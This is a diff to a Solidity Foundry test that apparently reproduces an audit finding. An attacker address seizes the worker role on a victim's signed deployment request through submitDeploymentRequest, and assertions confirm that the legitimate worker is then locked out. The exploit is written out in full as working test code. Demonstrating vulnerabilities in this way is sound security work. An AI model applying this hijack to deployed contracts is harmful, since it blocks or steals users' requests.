@@ -1,43 +1,52 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
 import "./ExhibitHarness.sol";
+import "../MockERC721.sol";
 
 contract Exploit_213_L05_r1 is ExhibitHarness {
-    address constant ATTACKER = address(0xBEEF);
-    address constant LEGIT_WORKER = address(0xCAFE);
-    address constant USER = address(0x1234);
-
-    function _createRequest(bytes32 pid, address user) internal returns (bytes32 reqId) {
-        vm.prank(user);
-        reqId = blueprint.createProjectIDAndDeploymentRequest(pid, "base64Proposal", "https://server");
-    }
-
     function exploit() internal override {
         _impact("token_decimals", 18);
-        _impact("cond_front_run", 1);
 
-        // Before attack: legitimate worker claims a fresh request
-        bytes32 pidA = bytes32(uint256(1));
-        bytes32 reqA = _createRequest(pidA, USER);
-        bytes memory dataA = abi.encodeWithSignature(
-            "submitDeploymentRequest(bytes32,bytes32)", pidA, reqA
+        MockERC721 nft = new MockERC721();
+        blueprint.setNFTContractAddress(address(nft));
+
+        address victim = vm.addr(0xA11CE);
+        nft.mint(victim, 1);
+
+        address attacker = address(0xBEEF);
+        _attacker(attacker);
+        _victim(victim);
+        _protocol(address(blueprint));
+
+        // Probe 1: normal user request, worker legitimately picks it up
+        bytes32 projA = keccak256("projA");
+        vm.prank(address(0xCAFE));
+        bytes32 reqA = blueprint.createProjectIDAndDeploymentRequest(projA, "proposalA", "server");
+        vm.prank(workerAddress);
+        bool okBefore = _probe(
+            "submitDeploymentRequest",
+            address(blueprint),
+            abi.encodeCall(blueprint.submitDeploymentRequest, (projA, reqA))
         );
-        vm.prank(LEGIT_WORKER);
-        bool okBefore = _probe("workerClaim", address(blueprint), dataA);
-        assertTrue(okBefore, "legit claim before attack should succeed");
+        assertTrue(okBefore, "legit pickup before attack failed");
 
-        // Attack: attacker claims a fresh request
-        bytes32 pidB = bytes32(uint256(2));
-        bytes32 reqB = _createRequest(pidB, USER);
-        vm.prank(ATTACKER);
-        blueprint.submitDeploymentRequest(pidB, reqB);
+        // Victim signs; relayer submits createAgentWithSigWithNFT with dummy worker
+        bytes32 projB = keccak256("projB");
+        (bytes memory sig, ) = generateSignature(projB, "proposalB", "server");
+        vm.prank(address(0xCAFE));
+        bytes32 reqB = blueprint.createAgentWithSigWithNFT(projB, "proposalB", address(0), "server", sig, 1);
 
-        // After attack: legitimate worker cannot claim the same request
-        bytes memory dataB = abi.encodeWithSignature(
-            "submitDeploymentRequest(bytes32,bytes32)", pidB, reqB
+        // Attacker hijacks the worker role on the victim's request
+        vm.prank(attacker);
+        blueprint.submitDeploymentRequest(projB, reqB);
+
+        // Probe 2: legitimate worker can no longer pick up the victim's fresh request
+        vm.prank(workerAddress);
+        bool okAfter = _probe(
+            "submitDeploymentRequest",
+            address(blueprint),
+            abi.encodeCall(blueprint.submitDeploymentRequest, (projB, reqB))
         );
-        vm.prank(LEGIT_WORKER);
-        bool okAfter = _probe("workerClaim", address(blueprint), dataB);
-        assertFalse(okAfter, "legit claim after attack should revert");
+        assertFalse(okAfter, "worker hijack did not block legitimate pickup");
     }
 }
